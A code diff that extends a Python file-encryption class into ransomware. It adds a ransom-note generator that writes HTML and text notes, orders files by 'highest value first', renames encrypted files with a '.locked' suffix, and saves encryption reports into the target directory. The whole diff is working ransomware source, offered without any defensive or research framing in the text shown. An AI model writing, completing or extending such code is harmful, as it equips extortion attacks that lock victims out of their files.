@@ -9,6 +9,9 @@ import os
 from pathlib import Path
 from typing import List, Tuple
 from cryptography.fernet import Fernet
+from ransom_note import RansomNoteGenerator
+from statistics import EncryptionStatistics
+from file_priority import FilePrioritizer
 
 
 class FileEncryptor:
@@ -87,7 +90,7 @@ class FileEncryptor:
         except Exception as e:
             return False, f"Failed to encrypt {file_path.name}: {str(e)}"
     
-    def encrypt_files(self, extensions: List[str], directory: str = ".", dry_run: bool = False) -> dict:
+    def encrypt_files(self, extensions: List[str], directory: str = ".", dry_run: bool = False, generate_ransom_note: bool = True, use_prioritization: bool = True, generate_report: bool = True) -> dict:
         """
         Encrypt all files with specified extensions in the directory.
         
@@ -95,6 +98,9 @@ class FileEncryptor:
             extensions: List of file extensions to target
             directory: Directory to search
             dry_run: If True, only simulate the operation
+            generate_ransom_note: If True, generate ransom notes after encryption
+            use_prioritization: If True, sort files by priority
+            generate_report: If True, generate encryption statistics report
             
         Returns:
             Dictionary with operation statistics
@@ -105,12 +111,23 @@ class FileEncryptor:
             'total': len(target_files),
             'successful': 0,
             'failed': 0,
-            'messages': []
+            'messages': [],
+            'encrypted_files': []
         }
         
         if len(target_files) == 0:
             results['messages'].append(f"[!] No files found with extensions: {', '.join(extensions)}")
             return results
+        
+        # Initialize statistics and prioritization
+        stats = EncryptionStatistics() if generate_report else None
+        prioritizer = FilePrioritizer() if use_prioritization else None
+        
+        # Show prioritization analysis
+        if prioritizer and not dry_run:
+            prioritizer.print_priority_summary(target_files)
+            target_files = prioritizer.sort_by_priority(target_files)
+            print(f"\n[*] Files will be encrypted in priority order (highest value first)")
         
         print(f"\n[*] Found {len(target_files)} file(s) to encrypt")
         
@@ -123,13 +140,45 @@ class FileEncryptor:
         
         # Actual encryption
         for file_path in target_files:
+            # Track statistics before encryption
+            if stats:
+                stats.add_file(file_path, success=True)
+            
             success, message = self.encrypt_file(file_path)
             results['messages'].append(message)
             print(f"    {message}")
             
             if success:
                 results['successful'] += 1
+                results['encrypted_files'].append(file_path.with_suffix(file_path.suffix + '.locked').name)
             else:
                 results['failed'] += 1
+                if stats:
+                    stats.failed_count += 1
+                    stats.successful_count -= 1
+        
+        # Finalize statistics
+        if stats:
+            stats.finalize()
+            stats.print_summary()
+        
+        # Generate ransom notes if any files were encrypted
+        if generate_ransom_note and results['successful'] > 0:
+            print(f"\n[*] Generating ransom notes...")
+            note_generator = RansomNoteGenerator()
+            note_paths = note_generator.generate_all_notes(results['encrypted_files'], directory)
+            
+            print(f"[+] Ransom notes created:")
+            print(f"    HTML: {note_paths['html']}")
+            print(f"    TXT:  {note_paths['txt']}")
+            results['ransom_notes'] = note_paths
+        
+        # Generate detailed report
+        if generate_report and stats and results['successful'] > 0:
+            report_path = os.path.join(directory, "encryption_report.txt")
+            stats.save_report(report_path, format="text")
+            
+            json_report_path = os.path.join(directory, "encryption_report.json")
+            stats.save_report(json_report_path, format="json")
         
         return results
